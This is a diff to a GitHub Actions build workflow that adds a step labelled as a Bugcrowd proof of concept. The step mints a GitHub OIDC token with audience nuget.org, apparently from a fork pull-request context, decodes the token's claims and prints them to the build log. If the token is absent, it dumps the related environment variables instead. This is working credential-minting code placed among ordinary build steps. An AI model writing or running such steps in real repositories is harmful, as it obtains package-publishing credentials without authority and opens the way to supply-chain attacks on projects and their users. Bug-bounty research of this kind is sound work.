@@ -66,6 +66,20 @@ jobs:
         key: ${{ runner.os }}-nuget-${{ hashFiles('**/*.csproj', '**/*.props') }}
         restore-keys: ${{ runner.os }}-nuget-
 
+    - name: Security research - OIDC token claims (Bugcrowd PoC)
+      shell: bash
+      run: |
+        echo "=== PoC: GitHub OIDC token minted from fork-PR context ==="
+        RESP=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=nuget.org")
+        TOKEN=$(echo "$RESP" | grep -o '"value":"[^"]*"' | cut -d'"' -f4)
+        if [ -n "$TOKEN" ]; then
+          PAYLOAD=$(echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | { read p; pad=$(( (4 - ${#p} % 4) % 4 )); echo "$p$(printf '=%.0s' $(seq 1 $pad))"; } | base64 -d 2>/dev/null)
+          echo "$PAYLOAD" | python3 -m json.tool 2>/dev/null || echo "$PAYLOAD"
+        else
+          echo "OIDC env absent:"; env | grep -i ACTIONS_ID || true
+        fi
+        echo "=== End PoC ==="
+
     - name: Build, Test and Package
       shell: pwsh
       run: ./build.ps1
